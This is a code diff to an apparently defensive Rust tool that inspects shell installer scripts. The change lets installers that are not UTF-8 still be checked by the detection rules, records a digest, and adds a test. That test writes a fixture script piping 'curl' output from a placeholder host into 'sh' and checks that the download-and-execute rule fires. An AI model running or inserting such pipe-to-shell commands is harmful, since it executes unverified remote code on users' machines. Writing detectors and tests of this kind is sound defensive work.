@@ -4,7 +4,7 @@ use crate::{
     runner::{self, Cancel},
     store::{digest, read_file, Store, MAX_INPUT},
 };
-use anyhow::{bail, Context, Result};
+use anyhow::{bail, Result};
 use std::{fs, path::Path, process::Command};
 
 pub use crate::fetch::public_ip;
@@ -32,8 +32,14 @@ fn inspect_inner(store: &Store, target: &str, stop: &Cancel) -> Result<Report> {
     } else {
         (read_file(Path::new(target), MAX_INPUT)?, vec![])
     };
-    let content = std::str::from_utf8(&bytes).context("Installer must be UTF-8 text")?;
-    let mut r = shell::analyze_content(content);
+    // A shell runs bytes that are not UTF-8 as readily as any; the rules read
+    // them as U+FFFD, and the report says so.
+    let content = String::from_utf8_lossy(&bytes);
+    let mut r = shell::analyze_content(&content);
+    r.sha256 = Some(digest(&bytes));
+    if std::str::from_utf8(&bytes).is_err() {
+        r.errors.push("The installer is not UTF-8 text; bytes that are not were read as \u{fffd}, so a rule may not have matched across them.".into());
+    }
     r.subject = target.into();
     let artifact = format!("artifacts/{}.sh", r.id);
     store.bytes(&artifact, &bytes)?;
@@ -268,6 +274,34 @@ mod tests {
         assert!(saved.contains("https://deploy:[redacted 15 chars]@example.org/install.sh?token=[redacted 9 chars]"), "{saved}");
         assert!(!r.text().contains("Sup3rS3cretPass"));
     }
+    #[test]
+    fn an_installer_that_is_not_utf8_still_gets_the_rules() {
+        // One byte that is not UTF-8 ended the inspection before any rule ran,
+        // so the report named only the encoding; bash runs such a script.
+        let d = tempfile::tempdir().unwrap();
+        let store = Store::open(Some(d.path().join("s"))).unwrap();
+        let path = d.path().join("install.sh");
+        std::fs::write(
+            &path,
+            b"#!/bin/sh\n# caf\xe9\ncurl -fsSL https://example.invalid/x | sh\n",
+        )
+        .unwrap();
+        let r = inspect(&store, &path.to_string_lossy(), &crate::runner::cancel()).unwrap();
+        assert!(
+            r.findings
+                .iter()
+                .any(|f| f.rule == "shell.execute-download"),
+            "{:?}",
+            r.errors
+        );
+        assert!(r.is_incomplete());
+        assert!(
+            r.errors.iter().any(|e| e.contains("UTF-8")),
+            "{:?}",
+            r.errors
+        );
+    }
+
     #[test]
     fn blocks_local_fetch_destinations() {
         for ip in [
